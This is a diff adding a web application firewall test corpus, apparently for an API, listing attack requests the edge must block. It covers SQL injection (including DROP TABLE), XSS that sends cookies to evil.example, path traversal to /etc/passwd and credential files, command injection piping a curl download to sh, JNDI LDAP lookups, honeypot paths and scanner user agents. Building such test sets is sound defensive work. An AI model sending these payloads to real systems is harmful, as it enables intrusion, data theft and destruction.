@@ -1,0 +1,61 @@
+# The attack corpus (spec 0020 AC-8, AC-9): one request per line, from the CRS
+# regression payloads and the OWASP testing guide. Every line must be blocked with the
+# CRS on and the edge in enforce mode, and recorded in observe mode.
+# Format: [UA <agent> ]<METHOD> <path>[ <JSON body>]
+
+# SQL injection
+GET /api/markets?country=1'%20OR%20'1'='1
+GET /api/markets?country=1%20UNION%20SELECT%20username,password%20FROM%20users--
+GET /api/public/v1/markets?query=x');DROP%20TABLE%20markets;--
+GET /api/geocode?q=1'%20AND%20SLEEP(5)--%20-
+GET /api/markets?wallet=admin'--
+GET /api/public/v1/markets?status=1%20AND%201=CONVERT(int,(SELECT%20@@version))
+POST /api/tx/build {"kind":"buy","marketId":"42' OR 1=1--","outcome":1}
+POST /api/faucet {"address":"x' UNION SELECT pg_sleep(10)--"}
+
+# Cross site scripting
+GET /?q=%3Cscript%3Ealert(1)%3C/script%3E
+GET /api/public/v1/markets?query=%3Cimg%20src=x%20onerror=alert(document.cookie)%3E
+GET /?next=javascript:alert(document.domain)
+GET /embed/market/1?theme=%3Csvg/onload=alert(1)%3E
+GET /api/geocode?q=%22%3E%3Ciframe%20src=javascript:alert(1)%3E
+POST /api/areas {"name":"<script>fetch('//evil.example/'+document.cookie)</script>","shape":{"kind":"rect","bbox":[0,0,1,1]}}
+
+# Path traversal and local files
+GET /api/markets?file=../../../../etc/passwd
+GET /?page=....//....//....//etc/passwd
+GET /api/geocode?q=%2e%2e%2f%2e%2e%2f%2e%2e%2fetc%2fpasswd
+GET /?include=/proc/self/environ
+
+# Command injection
+GET /api/geocode?q=;cat%20/etc/passwd
+GET /?cmd=%7Ccat%20/etc/passwd
+GET /?x=$(whoami)
+GET /api/markets?country=%60uname%20-a%60
+POST /api/rpc {"jsonrpc":"2.0","id":1,"method":"getBalance","params":["; curl http://evil.example/x | sh"]}
+
+# Remote file inclusion, template and expression injection
+GET /?include=http://evil.example/shell.txt?
+GET /?x=${jndi:ldap://evil.example/a}
+GET /api/public/v1/markets?query=%24%7Bjndi%3Aldap%3A%2F%2Fevil.example%2Fa%7D
+
+# Honeypots (our own rule 9500001)
+GET /wp-login.php
+GET /wp-admin/setup-config.php
+GET /xmlrpc.php
+GET /.env
+GET /.git/config
+GET /.aws/credentials
+GET /phpmyadmin/index.php
+GET /server-status
+GET /actuator/env
+GET /cgi-bin/test.cgi
+GET /config.php
+
+# Scanner user agents (our own rule 9500010)
+UA sqlmap/1.8.4#stable (https://sqlmap.org) GET /
+UA Mozilla/5.00 (Nikto/2.5.0) GET /
+UA Nuclei - Open-source project (github.com/projectdiscovery/nuclei) GET /api/markets
+UA masscan/1.3 (https://github.com/robertdavidgraham/masscan) GET /
+UA WPScan v3.8.25 (https://wpscan.com/wordpress-security-scanner) GET /
+UA gobuster/3.6 GET /
